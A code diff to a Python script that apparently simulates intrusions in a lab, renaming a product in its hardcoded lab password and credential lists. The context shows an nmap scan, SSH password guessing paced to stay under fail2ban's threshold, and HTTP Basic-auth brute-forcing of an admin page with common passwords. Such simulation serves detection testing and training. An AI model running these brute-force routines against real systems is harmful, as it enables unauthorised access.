@@ -54,7 +54,7 @@ C2 = "203.0.113.66"
 C2_PORT = 8000
 HOMES = [f"192.0.2.{n}" for n in range(11, 23)]
 
-LAB_PASSWORD = "Alveo2026!"  # operatore's password on lab-01: a lab account, nowhere else.
+LAB_PASSWORD = "Sentinel2026!"  # operatore's password on lab-01: a lab account, nowhere else.
 
 
 def _classify(msg):
@@ -305,7 +305,7 @@ def intrusion(log):
     nmap(src, ["-sS", "--top-ports", "50", "-T4"], log)
     log("pausa: l'attaccante prova piano, sotto la soglia di fail2ban (5 tentativi in un minuto)",
         "pause: the attacker goes slow, below the fail2ban threshold (5 attempts in a minute)")
-    for pw in ["operatore", "Operatore1", "alveo2025", "Alveo2025!"]:
+    for pw in ["operatore", "Operatore1", "sentinel2025", "Sentinel2025!"]:
         ssh_try(src, "operatore", pw, log)
         time.sleep(16)
     ssh_try(src, "operatore", LAB_PASSWORD, log, command="id && uname -n && uptime")
@@ -343,8 +343,8 @@ def hidden_post(log):
 def web_login(log):
     import base64
     src = "203.0.113.18"
-    for user, pw in [("admin", "admin"), ("admin", "password"), ("admin", "alveo"), ("administrator", "admin"), ("root", "root"),
-                     ("admin", "123456"), ("admin", "Alveo2026"), ("webmaster", "webmaster")]:
+    for user, pw in [("admin", "admin"), ("admin", "password"), ("admin", "sentinel"), ("administrator", "admin"), ("root", "root"),
+                     ("admin", "123456"), ("admin", "Sentinel2026"), ("webmaster", "webmaster")]:
         token = base64.b64encode(f"{user}:{pw}".encode()).decode()
         http_get(src, "/admin/", log, {"User-Agent": "Mozilla/5.0", "Authorization": f"Basic {token}"})
 
